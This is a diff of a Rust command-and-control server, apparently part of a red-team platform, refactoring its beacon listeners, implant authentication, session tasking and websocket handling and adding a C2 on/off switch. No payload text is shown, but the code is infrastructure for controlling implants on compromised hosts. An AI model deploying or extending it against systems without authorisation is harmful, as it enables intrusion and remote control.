@@ -1,30 +1,33 @@
-use std::collections::HashMap;
+use std::collections::{HashMap, HashSet};
+use std::convert::Infallible;
 use std::net::SocketAddr;
 use std::path::PathBuf;
-use std::sync::{Mutex, OnceLock};
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::Mutex;
 use std::time::Duration;
 
 use aes_gcm::aead::{Aead, KeyInit};
 use aes_gcm::{Aes256Gcm, Nonce};
 use axum::Json;
-use axum::body::{to_bytes, Body};
+use axum::Router;
+use axum::body::{Body, to_bytes};
 use axum::extract::ws::{Message, WebSocket, WebSocketUpgrade};
 use axum::extract::{FromRequestParts, Multipart, Path, Query, Request, State};
-use axum::response::Response;
-use axum::http::{HeaderMap, HeaderName, HeaderValue, header};
+use axum::http::{HeaderMap, HeaderName, HeaderValue, StatusCode, header};
 use axum::middleware::Next;
 use axum::response::IntoResponse;
+use axum::response::Response;
 use axum::routing::{get, post};
-use axum::Router;
 use base64::Engine;
 use rand::RngCore;
-use serde_json::{json, Value};
+use serde_json::{Value, json};
 use sha2::{Digest, Sha256};
-use sqlx::Row;
+use sqlx::{QueryBuilder, Row, Sqlite};
 use subtle::ConstantTimeEq;
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
 use tokio::net::TcpListener;
-use tokio::sync::watch;
+use tokio::sync::{mpsc, watch};
+use tokio_stream::wrappers::ReceiverStream;
 use uuid::Uuid;
 
 use crate::db::{DatabaseError, sqlite_time_now};
@@ -57,10 +60,6 @@ fn supported_listener_type(value: &str) -> bool {
         value,
         "http" | "http_beacon" | "https_beacon" | "tcp_reverse" | "websocket"
     )
-}
-
-fn shell_quote(value: &str) -> String {
-    format!("'{}'", value.replace('\'', "'\"'\"'"))
 }
 
 fn powershell_quote(value: &str) -> String {
@@ -150,7 +149,9 @@ fn decrypt_payload(key_b64: &str, encoded: &str) -> Result<Vec<u8>, ApiError> {
         .decode(encoded)
         .map_err(|_| ApiError::BadRequest("invalid encrypted beacon frame".into()))?;
     if raw.len() < 28 {
-        return Err(ApiError::BadRequest("encrypted beacon frame is too short".into()));
+        return Err(ApiError::BadRequest(
+            "encrypted beacon frame is too short".into(),
+        ));
     }
     let cipher = Aes256Gcm::new_from_slice(&key)
         .map_err(|_| ApiError::Internal("invalid listener encryption key".into()))?;
@@ -168,9 +169,15 @@ struct RunningListener {
     generation: String,
 }
 
-fn running_listeners() -> &'static Mutex<HashMap<String, RunningListener>> {
-    static LISTENERS: OnceLock<Mutex<HashMap<String, RunningListener>>> = OnceLock::new();
-    LISTENERS.get_or_init(|| Mutex::new(HashMap::new()))
+#[derive(Default)]
+pub struct C2Runtime {
+    listeners: Mutex<HashMap<String, RunningListener>>,
+    websocket_connections: Mutex<HashMap<String, String>>,
+    watchdog_active: AtomicBool,
+}
+
+fn websocket_connection_key(listener_id: &str, session_id: &str) -> String {
+    format!("{listener_id}\u{0}{session_id}")
 }
 
 #[derive(Clone)]
@@ -199,7 +206,9 @@ fn is_plaintext_client(headers: &HeaderMap) -> bool {
         .get(header::USER_AGENT)
         .and_then(|value| value.to_str().ok())
         .unwrap_or_default();
-    content_type.to_ascii_lowercase().contains("application/json")
+    content_type
+        .to_ascii_lowercase()
+        .contains("application/json")
         || accept.to_ascii_lowercase().contains("application/json")
         || user_agent.to_ascii_lowercase().contains("curl/")
 }
@@ -362,10 +371,7 @@ fn beacon_implant_uuid(runtime: &BeaconRuntime, headers: &HeaderMap, payload: &V
         .and_then(|value| value.to_str().ok())
         .unwrap_or_default();
     let token = session_token(headers).unwrap_or_default();
-    let digest = listener_token_hash(&format!(
-        "{}{}{}",
-        runtime.listener_id, user_agent, token
-    ));
+    let digest = listener_token_hash(&format!("{}{}{}", runtime.listener_id, user_agent, token));
     format!("http_{}", &digest[..24])
 }
 
@@ -384,10 +390,7 @@ async fn task_session_identity(
     Ok(row.map(|row| row.get::<String, _>("implant_uuid")))
 }
 
-async fn file_identities(
-    runtime: &BeaconRuntime,
-    file_id: &str,
-) -> Result<Vec<String>, ApiError> {
+async fn file_identities(runtime: &BeaconRuntime, file_id: &str) -> Result<Vec<String>, ApiError> {
     let rows = sqlx::query(
         "SELECT DISTINCT s.implant_uuid FROM c2_tasks t JOIN c2_sessions s ON s.id = t.session_id WHERE s.listener_id = ? AND json_valid(t.payload_json) AND json_extract(t.payload_json, '$.file_id') = ?",
     )
@@ -414,12 +417,11 @@ async fn listener_profile_response_headers(
     let Some(profile_id) = profile_id else {
         return Vec::new();
     };
-    let Ok(Some(profile)) = sqlx::query(
-        "SELECT response_headers_json FROM c2_profiles WHERE id = ?",
-    )
-    .bind(profile_id)
-    .fetch_optional(state.db.pool())
-    .await
+    let Ok(Some(profile)) =
+        sqlx::query("SELECT response_headers_json FROM c2_profiles WHERE id = ?")
+            .bind(profile_id)
+            .fetch_optional(state.db.pool())
+            .await
     else {
         return Vec::new();
     };
@@ -474,9 +476,8 @@ fn normalized_blob_suffix(value: &str) -> Option<String> {
     let mut characters = body.chars();
     let first = characters.next()?;
     if first.is_ascii_alphanumeric()
-        && characters.all(|character| {
-            character.is_ascii_alphanumeric() || matches!(character, '_' | '-')
-        })
+        && characters
+            .all(|character| character.is_ascii_alphanumeric() || matches!(character, '_' | '-'))
     {
         Some(suffix)
     } else {
@@ -521,9 +522,7 @@ fn beacon_authorized(headers: &HeaderMap, expected_hash: &str) -> bool {
                 .get(header::COOKIE)
                 .and_then(|value| value.to_str().ok())
         });
-    token.is_some_and(|token| {
-        constant_time_equal(&listener_token_hash(token), expected_hash)
-    })
+    token.is_some_and(|token| constant_time_equal(&listener_token_hash(token), expected_hash))
 }
 
 pub async fn require_permission(
@@ -538,12 +537,37 @@ pub async fn require_permission(
     };
     let (mut parts, body) = request.into_parts();
     let authenticated = Authenticated::from_request_parts(&mut parts, &state).await?;
+    if !c2_enabled(&state) {
+        return Ok((
+            StatusCode::SERVICE_UNAVAILABLE,
+            Json(json!({
+                "error": "c2_disabled",
+                "message": "C2 功能已在系统设置中关闭",
+                "enabled": false,
+            })),
+        )
+            .into_response());
+    }
     if !authenticated.0.has_permission(permission) {
         return Err(ApiError::Forbidden(format!(
             "missing permission: {permission}"
         )));
     }
     Ok(next.run(Request::from_parts(parts, body)).await)
+}
+
+fn c2_enabled(state: &AppState) -> bool {
+    state
+        .config_document
+        .read()
+        .ok()
+        .and_then(|document| {
+            document
+                .get("c2")
+                .and_then(|value| value.get("enabled"))
+                .and_then(serde_yaml::Value::as_bool)
+        })
+        .unwrap_or(true)
 }
 
 fn listener_json(row: &sqlx::sqlite::SqliteRow) -> Value {
@@ -711,32 +735,18 @@ pub fn router() -> Router<AppState> {
         .route("/api/c2/tasks/{id}", get(get_task))
         .route("/api/c2/tasks/{id}/cancel", post(cancel_task))
         .route("/api/c2/tasks/{id}/wait", get(wait_task))
-        .route(
-            "/api/c2/tasks/{id}/result-file",
-            get(download_result_file),
-        )
+        .route("/api/c2/tasks/{id}/result-file", get(download_result_file))
         .route("/api/c2/payloads/oneliner", post(payload_oneliner))
         .route("/api/c2/payloads/build", post(payload_build))
         .route("/api/c2/payloads/{id}/download", get(payload_download))
-        .route(
-            "/api/c2/events",
-            get(list_events).delete(delete_events),
-        )
+        .route("/api/c2/events", get(list_events).delete(delete_events))
         .route("/api/c2/events/stream", get(stream_events))
-        .route(
-            "/api/c2/profiles",
-            get(list_profiles).post(create_profile),
-        )
+        .route("/api/c2/profiles", get(list_profiles).post(create_profile))
         .route(
             "/api/c2/profiles/{id}",
-            get(get_profile)
-                .put(update_profile)
-                .delete(delete_profile),
+            get(get_profile).put(update_profile).delete(delete_profile),
         )
-        .route(
-            "/api/c2/files",
-            get(list_files),
-        )
+        .route("/api/c2/files", get(list_files))
         .route("/api/c2/files/upload", post(upload_file))
 }
 
@@ -757,13 +767,9 @@ async fn list_listeners(
     let mut visible = Vec::new();
     for row in rows {
         if authenticated.0.scope == "all"
-            || authorize_listener_row(
-                &state,
-                &authenticated,
-                &row.get::<String, _>("id"),
-            )
-            .await
-            .is_ok()
+            || authorize_listener_row(&state, &authenticated, &row.get::<String, _>("id"))
+                .await
+                .is_ok()
         {
             visible.push(row);
         }
@@ -837,10 +843,7 @@ async fn create_listener(
     })))
 }
 
-async fn listener_row(
-    state: &AppState,
-    id: &str,
-) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
+async fn listener_row(state: &AppState, id: &str) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
     sqlx::query(
         "SELECT id, project_id, name, type, bind_host, bind_port, profile_id, encryption_key, implant_token, implant_token_ciphertext, config_json, remark, owner_user_id, status, created_at, started_at, last_error FROM c2_listeners WHERE id = ?",
     )
@@ -856,25 +859,17 @@ async fn ensure_project_access(
     authenticated: &Authenticated,
     project_id: Option<&str>,
 ) -> Result<(), ApiError> {
-    let Some(project_id) = project_id.filter(|value| !value.is_empty()) else {
+    let Some(project_id) = project_id.filter(|value| !value.trim().is_empty()) else {
         return Ok(());
     };
-    if state.db.get_project(project_id).await?.is_none() {
-        return Err(ApiError::NotFound("project not found".into()));
-    }
-    if state
-        .db
-        .user_can_access_project(
-            &authenticated.0.user.id,
-            &authenticated.0.scope,
-            project_id,
-        )
-        .await?
-    {
-        Ok(())
-    } else {
-        Err(ApiError::Forbidden("project access denied".into()))
-    }
+    crate::access::ensure_project_access(
+        state,
+        &authenticated.0,
+        project_id,
+        None,
+        crate::access::MissingResource::Reject,
+    )
+    .await
 }
 
 async fn authorize_listener_row(
@@ -884,7 +879,11 @@ async fn authorize_listener_row(
 ) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
     let row = listener_row(state, id).await?;
     if authenticated.0.scope == "all"
-        || row.try_get::<Option<String>, _>("owner_user_id").ok().flatten().as_deref()
+        || row
+            .try_get::<Option<String>, _>("owner_user_id")
+            .ok()
+            .flatten()
+            .as_deref()
             == Some(authenticated.0.user.id.as_str())
     {
         return Ok(row);
@@ -896,11 +895,7 @@ async fn authorize_listener_row(
     if let Some(project_id) = project_id.as_deref()
         && state
             .db
-            .user_can_access_project(
-                &authenticated.0.user.id,
-                &authenticated.0.scope,
-                project_id,
-            )
+            .user_can_access_project(&authenticated.0.user.id, &authenticated.0.scope, project_id)
             .await?
     {
         return Ok(row);
@@ -926,12 +921,7 @@ async fn authorize_session_row(
     id: &str,
 ) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
     let row = session_row(state, id).await?;
-    authorize_listener_row(
-        state,
-        authenticated,
-        &row.get::<String, _>("listener_id"),
-    )
-    .await?;
+    authorize_listener_row(state, authenticated, &row.get::<String, _>("listener_id")).await?;
     Ok(row)
 }
 
@@ -941,12 +931,7 @@ async fn authorize_task_row(
     id: &str,
 ) -> Result<sqlx::sqlite::SqliteRow, ApiError> {
     let row = task_row(state, id).await?;
-    authorize_session_row(
-        state,
-        authenticated,
-        &row.get::<String, _>("session_id"),
-    )
-    .await?;
+    authorize_session_row(state, authenticated, &row.get::<String, _>("session_id")).await?;
     Ok(row)
 }
 
@@ -991,22 +976,29 @@ async fn update_listener(
             "cannot modify bind address while listener is running".into(),
         ));
     }
-    let config = payload
-        .get("config")
-        .cloned()
-        .unwrap_or_else(|| {
-            serde_json::from_str(&current.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}))
-        });
+    let config = payload.get("config").cloned().unwrap_or_else(|| {
+        serde_json::from_str(&current.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}))
+    });
     let project_id = payload
         .get("project_id")
         .and_then(Value::as_str)
         .map(str::to_owned)
-        .or_else(|| current.try_get::<Option<String>, _>("project_id").ok().flatten());
+        .or_else(|| {
+            current
+                .try_get::<Option<String>, _>("project_id")
+                .ok()
+                .flatten()
+        });
     let profile_id = payload
         .get("profile_id")
         .and_then(Value::as_str)
         .map(str::to_owned)
-        .or_else(|| current.try_get::<Option<String>, _>("profile_id").ok().flatten());
+        .or_else(|| {
+            current
+                .try_get::<Option<String>, _>("profile_id")
+                .ok()
+                .flatten()
+        });
     let remark = payload
         .get("remark")
         .and_then(Value::as_str)
@@ -1065,33 +1057,19 @@ async fn start_listener(
             )));
         }
     }
-    let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
-        .unwrap_or_else(|_| json!({}));
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
     let checkin_path = validate_route_path(&configured_path(
         &config,
         "beacon_check_in_path",
         "/check_in",
     ))?;
-    let tasks_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_tasks_path",
-        "/tasks",
-    ))?;
-    let result_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_result_path",
-        "/result",
-    ))?;
-    let upload_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_upload_path",
-        "/upload",
-    ))?;
-    let file_path = validate_route_path(&configured_path(
-        &config,
-        "beacon_file_path",
-        "/file/",
-    ))?;
+    let tasks_path = validate_route_path(&configured_path(&config, "beacon_tasks_path", "/tasks"))?;
+    let result_path =
+        validate_route_path(&configured_path(&config, "beacon_result_path", "/result"))?;
+    let upload_path =
+        validate_route_path(&configured_path(&config, "beacon_upload_path", "/upload"))?;
+    let file_path = validate_route_path(&configured_path(&config, "beacon_file_path", "/file/"))?;
     let file_route = file_route(&file_path);
     let bind_host = row.get::<String, _>("bind_host");
     let bind_port = row.get::<i64, _>("bind_port");
@@ -1106,7 +1084,9 @@ async fn start_listener(
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
     {
-        let mut listeners = running_listeners()
+        let mut listeners = state
+            .c2_runtime
+            .listeners
             .lock()
             .map_err(|_| ApiError::Internal("listener registry lock poisoned".into()))?;
         if listeners.contains_key(&id) {
@@ -1149,7 +1129,7 @@ async fn start_listener(
                 }
             })
             .await;
-        if let Ok(mut listeners) = running_listeners().lock()
+        if let Ok(mut listeners) = serve_state.c2_runtime.listeners.lock()
             && listeners
                 .get(&serve_id)
                 .is_some_and(|listener| listener.generation == generation)
@@ -1213,17 +1193,30 @@ async fn stop_listener(
     Path(id): Path<String>,
 ) -> Result<Json<Value>, ApiError> {
     authorize_listener_row(&state, &authenticated, &id).await?;
-    if let Ok(mut listeners) = running_listeners().lock()
+    if let Ok(mut listeners) = state.c2_runtime.listeners.lock()
         && let Some(running) = listeners.remove(&id)
     {
         let _ = running.stop.send(true);
+    }
+    if let Ok(mut connections) = state.c2_runtime.websocket_connections.lock() {
+        let prefix = format!("{id}\u{0}");
+        connections.retain(|key, _| !key.starts_with(&prefix));
     }
     sqlx::query("UPDATE c2_listeners SET status = 'stopped' WHERE id = ?")
         .bind(&id)
         .execute(state.db.pool())
         .await
         .map_err(DatabaseError::from)?;
-    emit_event(&state, "info", "listener", None, None, "listener stopped", json!({"listener_id": id})).await;
+    emit_event(
+        &state,
+        "info",
+        "listener",
+        None,
+        None,
+        "listener stopped",
+        json!({"listener_id": id}),
+    )
+    .await;
     Ok(Json(json!({ "stopped": true })))
 }
 
@@ -1241,18 +1234,19 @@ async fn start_https_listener(
     row: &sqlx::sqlite::SqliteRow,
 ) -> Result<Json<Value>, ApiError> {
     ensure_rustls_provider();
-    let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
-        .unwrap_or_else(|_| json!({}));
-    let checkin_path =
-        validate_route_path(&configured_path(&config, "beacon_check_in_path", "/check_in"))?;
-    let tasks_path =
-        validate_route_path(&configured_path(&config, "beacon_tasks_path", "/tasks"))?;
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
+    let checkin_path = validate_route_path(&configured_path(
+        &config,
+        "beacon_check_in_path",
+        "/check_in",
+    ))?;
+    let tasks_path = validate_route_path(&configured_path(&config, "beacon_tasks_path", "/tasks"))?;
     let result_path =
         validate_route_path(&configured_path(&config, "beacon_result_path", "/result"))?;
     let upload_path =
         validate_route_path(&configured_path(&config, "beacon_upload_path", "/upload"))?;
-    let file_path =
-        validate_route_path(&configured_path(&config, "beacon_file_path", "/file/"))?;
+    let file_path = validate_route_path(&configured_path(&config, "beacon_file_path", "/file/"))?;
     let file_route = file_route(&file_path);
     let bind_address = format!(
         "{}:{}",
@@ -1268,30 +1262,31 @@ async fn start_https_listener(
         .map_err(|error| ApiError::Internal(error.to_string()))?;
     let configured_cert = configured_path(&config, "tls_cert_path", "");
     let configured_key = configured_path(&config, "tls_key_path", "");
-    let (certificate, private_key) =
-        if !configured_cert.is_empty() && !configured_key.is_empty() {
-            (
-                tokio::fs::read(&configured_cert)
-                    .await
-                    .map_err(|error| ApiError::BadRequest(format!("failed to read TLS certificate: {error}")))?,
-                tokio::fs::read(&configured_key)
-                    .await
-                    .map_err(|error| ApiError::BadRequest(format!("failed to read TLS key: {error}")))?,
-            )
-        } else {
-            let generated = rcgen::generate_simple_self_signed(vec![
-                "localhost".into(),
-                "127.0.0.1".into(),
-            ])
-            .map_err(|error| ApiError::Internal(format!("failed to generate TLS certificate: {error}")))?;
-            (
-                generated.cert.pem().into_bytes(),
-                generated.key_pair.serialize_pem().into_bytes(),
-            )
-        };
+    let (certificate, private_key) = if !configured_cert.is_empty() && !configured_key.is_empty() {
+        (
+            tokio::fs::read(&configured_cert).await.map_err(|error| {
+                ApiError::BadRequest(format!("failed to read TLS certificate: {error}"))
+            })?,
+            tokio::fs::read(&configured_key).await.map_err(|error| {
+                ApiError::BadRequest(format!("failed to read TLS key: {error}"))
+            })?,
+        )
+    } else {
+        let generated =
+            rcgen::generate_simple_self_signed(vec!["localhost".into(), "127.0.0.1".into()])
+                .map_err(|error| {
+                    ApiError::Internal(format!("failed to generate TLS certificate: {error}"))
+                })?;
+        (
+            generated.cert.pem().into_bytes(),
+            generated.key_pair.serialize_pem().into_bytes(),
+        )
+    };
     let tls = axum_server::tls_rustls::RustlsConfig::from_pem(certificate, private_key)
         .await
-        .map_err(|error| ApiError::BadRequest(format!("invalid TLS certificate or key: {error}")))?;
+        .map_err(|error| {
+            ApiError::BadRequest(format!("invalid TLS certificate or key: {error}"))
+        })?;
     let token = listener_implant_token(state, row).await?;
     let encryption_key = listener_encryption_key(state, id, row).await?;
     let response_headers = listener_profile_response_headers(state, row).await;
@@ -1312,7 +1307,9 @@ async fn start_https_listener(
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
     {
-        let mut listeners = running_listeners()
+        let mut listeners = state
+            .c2_runtime
+            .listeners
             .lock()
             .map_err(|_| ApiError::Internal("listener registry lock poisoned".into()))?;
         if listeners.contains_key(id) {
@@ -1339,7 +1336,7 @@ async fn start_https_listener(
             .handle(handle)
             .serve(app.into_make_service())
             .await;
-        if let Ok(mut listeners) = running_listeners().lock()
+        if let Ok(mut listeners) = serve_state.c2_runtime.listeners.lock()
             && listeners
                 .get(&serve_id)
                 .is_some_and(|listener| listener.generation == generation)
@@ -1348,12 +1345,13 @@ async fn start_https_listener(
         }
         if let Err(error) = result {
             let message = format!("listener runtime stopped unexpectedly: {error}");
-            let _ =
-                sqlx::query("UPDATE c2_listeners SET status = 'failed', last_error = ? WHERE id = ?")
-                    .bind(&message)
-                    .bind(&serve_id)
-                    .execute(serve_state.db.pool())
-                    .await;
+            let _ = sqlx::query(
+                "UPDATE c2_listeners SET status = 'failed', last_error = ? WHERE id = ?",
+            )
+            .bind(&message)
+            .bind(&serve_id)
+            .execute(serve_state.db.pool())
+            .await;
             emit_event(
                 &serve_state,
                 "error",
@@ -1405,14 +1403,14 @@ async fn start_websocket_listener(
     id: &str,
     row: &sqlx::sqlite::SqliteRow,
 ) -> Result<Json<Value>, ApiError> {
-    let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
-        .unwrap_or_else(|_| json!({}));
-    let default_path = if configured_path(&config, "beacon_check_in_path", "/check_in") == "/check_in"
-    {
-        "/ws"
-    } else {
-        &configured_path(&config, "beacon_check_in_path", "/check_in")
-    };
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
+    let default_path =
+        if configured_path(&config, "beacon_check_in_path", "/check_in") == "/check_in" {
+            "/ws"
+        } else {
+            &configured_path(&config, "beacon_check_in_path", "/check_in")
+        };
     let ws_path = validate_route_path(&configured_path(&config, "beacon_ws_path", default_path))?;
     let bind_address = format!(
         "{}:{}",
@@ -1436,7 +1434,9 @@ async fn start_websocket_listener(
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
     {
-        let mut listeners = running_listeners()
+        let mut listeners = state
+            .c2_runtime
+            .listeners
             .lock()
             .map_err(|_| ApiError::Internal("listener registry lock poisoned".into()))?;
         if listeners.contains_key(id) {
@@ -1461,7 +1461,7 @@ async fn start_websocket_listener(
                 wait_for_listener_stop(&mut stop_rx).await;
             })
             .await;
-        if let Ok(mut listeners) = running_listeners().lock()
+        if let Ok(mut listeners) = serve_state.c2_runtime.listeners.lock()
             && listeners
                 .get(&serve_id)
                 .is_some_and(|listener| listener.generation == generation)
@@ -1470,12 +1470,13 @@ async fn start_websocket_listener(
         }
         if let Err(error) = result {
             let message = format!("listener runtime stopped unexpectedly: {error}");
-            let _ =
-                sqlx::query("UPDATE c2_listeners SET status = 'failed', last_error = ? WHERE id = ?")
-                    .bind(&message)
-                    .bind(&serve_id)
-                    .execute(serve_state.db.pool())
-                    .await;
+            let _ = sqlx::query(
+                "UPDATE c2_listeners SET status = 'failed', last_error = ? WHERE id = ?",
+            )
+            .bind(&message)
+            .bind(&serve_id)
+            .execute(serve_state.db.pool())
+            .await;
             emit_event(
                 &serve_state,
                 "error",
@@ -1515,8 +1516,8 @@ async fn start_tcp_listener(
     id: &str,
     row: &sqlx::sqlite::SqliteRow,
 ) -> Result<Json<Value>, ApiError> {
-    let config: Value = serde_json::from_str(&row.get::<String, _>("config_json"))
-        .unwrap_or_else(|_| json!({}));
+    let config: Value =
+        serde_json::from_str(&row.get::<String, _>("config_json")).unwrap_or_else(|_| json!({}));
     let allow_legacy_shell = config
         .get("allow_legacy_shell")
         .and_then(Value::as_bool)
@@ -1543,7 +1544,9 @@ async fn start_tcp_listener(
     let generation = Uuid::new_v4().to_string();
     let (stop_tx, mut stop_rx) = watch::channel(false);
     {
-        let mut listeners = running_listeners()
+        let mut listeners = state
+            .c2_runtime
+            .listeners
             .lock()
             .map_err(|_| ApiError::Internal("listener registry lock poisoned".into()))?;
         if listeners.contains_key(id) {
@@ -1589,7 +1592,7 @@ async fn start_tcp_listener(
                 _ = wait_for_listener_stop(&mut stop_rx) => break,
             }
         }
-        if let Ok(mut listeners) = running_listeners().lock()
+        if let Ok(mut listeners) = runtime.app.c2_runtime.listeners.lock()
             && listeners
                 .get(&serve_id)
                 .is_some_and(|listener| listener.generation == generation)
@@ -1633,8 +1636,29 @@ async fn take_task_envelopes(
     session_id: &str,
     limit: usize,
 ) -> Result<Vec<Value>, ApiError> {
+    let listener_type = sqlx::query_scalar::<_, String>(
+        "SELECT l.type FROM c2_sessions s JOIN c2_listeners l ON l.id = s.listener_id WHERE s.id = ?",
+    )
+    .bind(session_id)
+    .fetch_optional(app.db.pool())
+    .await
+    .map_err(DatabaseError::from)?;
+    let mut effective_limit = limit;
+    if listener_type.as_deref() == Some("tcp_reverse") {
+        let active = sqlx::query_scalar::<_, i64>(
+            "SELECT COUNT(*) FROM c2_tasks WHERE session_id = ? AND status IN ('sent','running')",
+        )
+        .bind(session_id)
+        .fetch_one(app.db.pool())
+        .await
+        .map_err(DatabaseError::from)?;
+        if active > 0 {
+            return Ok(Vec::new());
+        }
+        effective_limit = 1;
+    }
     let mut tasks = Vec::new();
-    for _ in 0..limit {
+    for _ in 0..effective_limit {
         let Some(task) = take_next_task(app, session_id).await? else {
             break;
         };
@@ -1643,15 +1667,21 @@ async fn take_task_envelopes(
     Ok(tasks)
 }
 
+pub async fn pop_tasks_for_beacon(
+    state: &AppState,
+    session_id: &str,
+    limit: usize,
+) -> Result<Vec<Value>, ApiError> {
+    take_task_envelopes(state, session_id, limit).await
+}
+
 async fn websocket_upgrade(
     websocket: WebSocketUpgrade,
     State(runtime): State<BeaconRuntime>,
     headers: HeaderMap,
 ) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
-        return Err(ApiError::Unauthorized(
-            "invalid implant credentials".into(),
-        ));
+        return Err(ApiError::Unauthorized("invalid implant credentials".into()));
     }
     Ok(websocket.on_upgrade(move |socket| websocket_session(socket, runtime)))
 }
@@ -1716,8 +1746,16 @@ async fn websocket_session(mut socket: WebSocket, runtime: BeaconRuntime) {
     if session_id.is_empty() {
         return;
     }
+    let connection_key = websocket_connection_key(&runtime.listener_id, &session_id);
+    let connection_id = Uuid::new_v4().to_string();
+    if let Ok(mut connections) = runtime.app.c2_runtime.websocket_connections.lock() {
+        connections.insert(connection_key.clone(), connection_id.clone());
+    }
     let mut poll = tokio::time::interval(Duration::from_millis(500));
     loop {
+        if !websocket_connection_owns(&runtime.app, &connection_key, &connection_id) {
+            break;
+        }
         tokio::select! {
             message = websocket_receive(&mut socket, &runtime.encryption_key) => {
                 match message {
@@ -1733,6 +1771,9 @@ async fn websocket_session(mut socket: WebSocket, runtime: BeaconRuntime) {
                 }
             }
             _ = poll.tick() => {
+                if !websocket_connection_owns(&runtime.app, &connection_key, &connection_id) {
+                    break;
+                }
                 if let Ok(tasks) = take_task_envelopes(&runtime.app, &session_id, 10).await {
                     for task in tasks {
                         if websocket_send(&mut socket, &runtime.encryption_key, "task", task).await.is_err() {
@@ -1743,10 +1784,50 @@ async fn websocket_session(mut socket: WebSocket, runtime: BeaconRuntime) {
             }
         }
     }
-    let _ = sqlx::query("UPDATE c2_sessions SET status = 'dead' WHERE id = ?")
-        .bind(&session_id)
+    detach_websocket_connection(&runtime, &connection_key, &connection_id, &session_id).await;
+}
+
+fn websocket_connection_owns(state: &AppState, key: &str, connection_id: &str) -> bool {
+    state
+        .c2_runtime
+        .websocket_connections
+        .lock()
+        .ok()
+        .and_then(|connections| connections.get(key).cloned())
+        .is_some_and(|current| current == connection_id)
+}
+
+async fn detach_websocket_connection(
+    runtime: &BeaconRuntime,
+    key: &str,
+    connection_id: &str,
+    session_id: &str,
+) {
+    let owned = runtime
+        .app
+        .c2_runtime
+        .websocket_connections
+        .lock()
+        .ok()
+        .is_some_and(|mut connections| {
+            if connections
+                .get(key)
+                .is_some_and(|current| current == connection_id)
+            {
+                connections.remove(key);
+                true
+            } else {
+                false
+            }
+        });
+    if owned {
+        let _ = sqlx::query(
+            "UPDATE c2_sessions SET status = 'dead' WHERE id = ? AND status IN ('active','sleeping')",
+        )
+        .bind(session_id)
         .execute(runtime.app.db.pool())
         .await;
+    }
 }
 
 async fn read_tcp_frame(stream: &mut tokio::net::TcpStream) -> Result<Option<String>, ApiError> {
@@ -1788,10 +1869,7 @@ async fn write_tcp_frame(
     Ok(())
 }
 
-async fn tcp_session_belongs(
-    runtime: &BeaconRuntime,
-    session_id: &str,
-) -> Result<bool, ApiError> {
+async fn tcp_session_belongs(runtime: &BeaconRuntime, session_id: &str) -> Result<bool, ApiError> {
     let count = sqlx::query_scalar::<_, i64>(
         "SELECT COUNT(*) FROM c2_sessions WHERE id = ? AND listener_id = ?",
     )
@@ -1840,9 +1918,7 @@ async fn handle_tcp_beacon(
         let envelope: Value = serde_json::from_slice(&plaintext)
             .map_err(|_| ApiError::BadRequest("invalid TCP beacon envelope".into()))?;
         let supplied_token = text(&envelope, "token");
-        if supplied_token.is_empty()
-            || listener_token_hash(&supplied_token) != runtime.token_hash
-        {
+        if supplied_token.is_empty() || listener_token_hash(&supplied_token) != runtime.token_hash {
             break;
         }
         let operation = text(&envelope, "op");
@@ -1865,13 +1941,9 @@ async fn handle_tcp_beacon(
                     metadata.insert("transport".into(), Value::String("tcp_beacon".into()));
                     metadata.insert("remote".into(), Value::String(peer.to_string()));
                 }
-                let response = ingest_beacon_checkin(
-                    runtime.clone(),
-                    &HeaderMap::new(),
-                    check.clone(),
-                    false,
-                )
-                .await?;
+                let response =
+                    ingest_beacon_checkin(runtime.clone(), &HeaderMap::new(), check.clone(), false)
+                        .await?;
                 let session_id = response
                     .get("session_id")
                     .and_then(Value::as_str)
@@ -1908,9 +1980,9 @@ async fn handle_tcp_beacon(
                 let upload = envelope.get("upload").cloned().unwrap_or_else(|| json!({}));
                 let task_id = text(&upload, "task_id");
                 if task_id.is_empty()
-                    || task_id
-                        .chars()
-                        .any(|character| !(character.is_ascii_alphanumeric() || matches!(character, '-' | '_')))
+                    || task_id.chars().any(|character| {
+                        !(character.is_ascii_alphanumeric() || matches!(character, '-' | '_'))
+                    })
                 {
                     break;
                 }
@@ -2052,9 +2124,7 @@ async fn beacon_checkin(
     body: Body,
 ) -> Result<Response, ApiError> {
     if !beacon_authorized(&headers, &runtime.token_hash) {
-        return Err(ApiError::Unauthorized(
-            "invalid implant credentials".into(),
-        ));
+        return Err(ApiError::Unauthorized("invalid implant credentials".into()));
     }
     let (mut payload, encrypted) =
         decode_beacon_json(&runtime, &headers, body, 1024 * 1024).await?;
@@ -2141,17 +2211,20 @@ async fn ingest_beacon_checkin(
         .unwrap_or_else(|| json!({}))
         .to_string();
     let now = sqlite_time_now();
-    let existing = sqlx::query_scalar::<_, String>(
-        "SELECT id FROM c2_sessions WHERE listener_id = ? AND implant_uuid = ?",
+    let existing = sqlx::query(
+        "SELECT id, sleep_seconds, jitter_percent FROM c2_sessions WHERE listener_id = ? AND implant_uuid = ?",
     )
     .bind(&runtime.listener_id)
     .bind(&implant_uuid)
     .fetch_optional(runtime.app.db.pool())
     .await
     .map_err(DatabaseError::from)?;
-    let session_id = if let Some(session_id) = existing {
+    let (session_id, effective_sleep, effective_jitter) = if let Some(existing) = existing {
+        let session_id = existing.get::<String, _>("id");
